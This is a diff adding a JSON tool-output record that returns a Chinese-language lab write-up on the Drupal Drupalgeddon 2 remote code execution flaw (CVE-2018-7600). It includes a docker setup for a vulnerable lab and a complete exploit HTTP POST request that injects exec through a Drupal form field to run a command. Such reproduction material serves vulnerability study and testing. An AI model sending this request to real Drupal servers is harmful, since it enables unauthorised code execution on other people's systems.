@@ -1,0 +1,19 @@
+{
+  "tool": "knowledge_read",
+  "ok": true,
+  "simulated": false,
+  "summary": "drupal / CVE-2018-7600 正文 1594/1594 字节",
+  "evidence": {
+    "slug": "drupal__CVE-2018-7600",
+    "component": "drupal",
+    "cve": "CVE-2018-7600",
+    "title": "Drupal Drupalgeddon 2 未授权远程代码执行漏洞（CVE-2018-7600）",
+    "body": "# Drupal Drupalgeddon 2 未授权远程代码执行漏洞（CVE-2018-7600）\n\nDrupal 是一个使用 PHP 编写的免费开源的 Web 内容管理框架。\n\n在 Drupal 7.58 之前的版本、8.3.9 之前的 8.x 版本、8.4.6 之前的 8.4.x 版本和 8.5.1 之前的 8.5.x 版本中存在远程代码执行漏洞。该漏洞影响了多个具有默认或常见模块配置的子系统，包括 Form API。\n\n参考链接：\n\n- <https://www.drupal.org/sa-core-2018-002>\n- <https://research.checkpoint.com/uncovering-drupalgeddon-2/>\n\n## 环境搭建\n\n执行如下命令启动一个存在漏洞的 Drupal 8.5.0 服务器：\n\n```\ndocker compose up -d\n```\n\n环境启动后，访问 `http://your-ip:8080/` 将会看到 Drupal 的安装页面。使用\"标准\"配置文件完成 Drupal 安装。由于环境中没有 MySQL，安装时应选择 SQLite 数据库。安装完成后，即可开始漏洞利用。\n\n## 漏洞复现\n\n参考 [a2u/CVE-2018-7600](https://github.com/a2u/CVE-2018-7600/blob/master/exploit.py)，我们可以向 Drupal 发送以下请求：\n\n```\nPOST /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax HTTP/1.1\nHost: your-ip:8080\nAccept-Encoding: gzip, deflate\nAccept: */*\nAccept-Language: en\nUser-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)\nConnection: close\nContent-Type: application/x-www-form-urlencoded\nContent-Length: 103\n\nform_id=user_register_form&_drupal_ajax=1&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id\n```\n\n代码执行成功后，id 命令将被执行：\n\n![](1.png)\n",
+    "bytes": 1594,
+    "returned": 1594,
+    "truncated": false
+  },
+  "conclusion": null,
+  "errorKind": null,
+  "rawOutputRef": null
+}
